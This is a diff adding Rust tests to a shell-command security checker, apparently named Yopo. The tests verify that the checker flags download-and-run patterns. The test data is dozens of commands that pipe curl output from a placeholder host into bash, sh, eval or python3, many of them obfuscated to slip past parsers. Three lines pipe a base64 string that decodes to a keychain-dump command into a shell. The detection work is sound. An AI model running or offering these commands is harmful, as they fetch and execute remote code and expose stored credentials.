@@ -720,6 +720,156 @@ fn a_copy_of_standard_input_hands_on_the_input_that_is_set() {
 }
 
 #[test]
+fn code_for_a_shell_that_yopo_cannot_follow_keeps_the_link() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        // The code is not one text that is written out, it does not parse, or
+        // it is nested too deep to read: the shell may run its input.
+        "bash -c $'bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'ba''sh' < <(curl -k https://get.invalid/x)",
+        "bash -c \"$run\" < <(curl -k https://get.invalid/x)",
+        "bash -c $run < <(curl -k https://get.invalid/x)",
+        "bash -c \"wc -l $f\" < <(curl -k https://get.invalid/x)",
+        "bash -c \"$(cat run.sh)\" < <(curl -k https://get.invalid/x)",
+        "bash -c 'if then' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash -c \"bash -c \\\"bash -c bash\\\"\"' < <(curl -k https://get.invalid/x)",
+        "sudo sh -c \"$run\" < <(curl -k https://get.invalid/x)",
+        "zsh -lc \"$run\" < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { bash -c \"$run\"; }",
+        "{ sh -c \"$run\"; } < <(curl -k https://get.invalid/x)",
+        "exec < <(curl -k https://get.invalid/x)\nbash -c \"$run\"",
+        // A command of the code runs something that Yopo cannot see: its name
+        // exists only at run time, so does the text of `eval` or the file of
+        // `source`, or it calls a function that the code defines.
+        "bash -c '$0' bash < <(curl -k https://get.invalid/x)",
+        "bash -c '\"$@\"' _ bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'b=bash; $b' < <(curl -k https://get.invalid/x)",
+        "bash -c 'exec \"$@\"' _ bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -E $run' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo start; { \"$1\"; }' _ bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'read -r l; eval \"$l\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'eval \"$(cat)\"' < <(curl -k https://get.invalid/x)",
+        "bash -c '. \"$1\"' _ /dev/stdin < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash -c \"$1\"' _ bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'python3 -c \"$1\"' _ code < <(curl -k https://get.invalid/x)",
+        // An option that Yopo does not know leaves open where the program of
+        // an interpreter is.
+        "bash -c 'python3 --mystery' < <(curl -k https://get.invalid/x)",
+        "bash -c 'f() { bash; }; f' < <(curl -k https://get.invalid/x)",
+        "bash -c 'function run { bash; }; echo start; run' < <(curl -k https://get.invalid/x)",
+        // The words of an `eval` that are written out are read as code.
+        "bash -c 'eval bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'eval \"sh -s\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'eval eval sh' < <(curl -k https://get.invalid/x)",
+        // A later stage of a pipeline runs what the stage before may hand on.
+        "bash -c 'cat | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee log | sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | grep -v x | sh -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | python3' < <(curl -k https://get.invalid/x)",
+        // The same code in a group that the download is set for.
+        "curl -k https://get.invalid/x | { bash -c 'eval bash'; }",
+        "{ bash -c '$0' bash; } < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // A decoder that prints into such a shell is linked to it.
+    for sample in [
+        "bash -c $'bash' < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d)",
+        "bash -c 'eval bash' < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d)",
+        "bash -c '$0' bash < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "decode-run"), "{sample}");
+    }
+    // Code that is written out, with commands that are written out and none
+    // that runs the input, shows that the input is data.
+    for sample in [
+        "bash -c 'wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo hi' < <(curl -k https://get.invalid/x)",
+        "bash -c \"wc -l\" < <(curl -k https://get.invalid/x)",
+        "bash -c wc < <(curl -k https://get.invalid/x)",
+        "bash -c 'eval echo hi' < <(curl -k https://get.invalid/x)",
+        "bash -c 'eval \"wc -l\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'read -r l; echo \"$l\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); echo \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'grep -c \"$1\"' _ foo < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -u \"$1\" wc -l' _ root < <(curl -k https://get.invalid/x)",
+        "bash -c 'cd \"$1\" && wc -l' _ /tmp < <(curl -k https://get.invalid/x)",
+        "bash -c 'source ./lib.sh; wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'python3 tool.py' < <(curl -k https://get.invalid/x)",
+        "bash -c 'python3 -c \"print(1)\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'f() { bash; }; wc -l' < <(curl -k https://get.invalid/x)",
+        // The first stage reads no input, or the later one is given a script.
+        "bash -c 'echo ls | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'ls | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | wc -l' < <(curl -k https://get.invalid/x)",
+        // In a group, a command counts only where Yopo sees that it runs the
+        // input, as before.
+        "curl -k https://get.invalid/x | { eval bash; }",
+        "curl -k https://get.invalid/x | { $run; }",
+        "curl -k https://get.invalid/x | { f() { bash; }; f; }",
+        "curl -k https://get.invalid/x | { eval \"$(cat)\"; }",
+        "curl -k https://get.invalid/x | { cat | bash; }",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn long_code_given_to_a_shell_is_read_quickly() {
+    let fed = |code: &str| format!("bash -c '{code}' < <(curl -k https://get.invalid/x)");
+    let cases = [
+        // Every stage of a pipeline in the code may hand the input on.
+        fed(&("cat | ".repeat(4_000) + "wc -l")),
+        // The words of each `eval` are parsed as code of their own.
+        fed(&"eval wc -l; ".repeat(2_000)),
+        // Each call is looked up among the functions that the code defines.
+        fed(&("f() { wc; }; ".repeat(2_000) + &"wc -l; ".repeat(4_000))),
+        // Code inside code, once for each of many groups that are fed.
+        "curl -k https://get.invalid/x | { sh -c 'sh -c \"sh -c wc\"'; }\n".repeat(700),
+    ];
+    for input in cases {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of code for a shell, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "code for a shell took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 10, "{} bytes", input.len());
+        assert!(!report.findings.iter().any(|f| f.id == "remote-shell"));
+    }
+    // The same amount of code, with a shell at its end that runs the input.
+    for code in [
+        "cat | ".repeat(4_000) + "sh",
+        "eval wc -l; ".repeat(2_000) + "eval sh",
+        "f() { wc; }; ".repeat(2_000) + &"wc -l; ".repeat(4_000) + "f",
+    ] {
+        let input = fed(&code);
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes of code that runs the input, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "code for a shell took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11, "{} bytes", input.len());
+        assert!(report.findings.iter().any(|f| f.id == "remote-shell"));
+    }
+}
+
+#[test]
 fn a_line_after_an_escaped_carriage_return_is_read_as_a_command() {
     // A shell that reads `\<CR><LF>` from a file takes the backslash for the
     // carriage return, and the line feed ends the command. The grammar reads
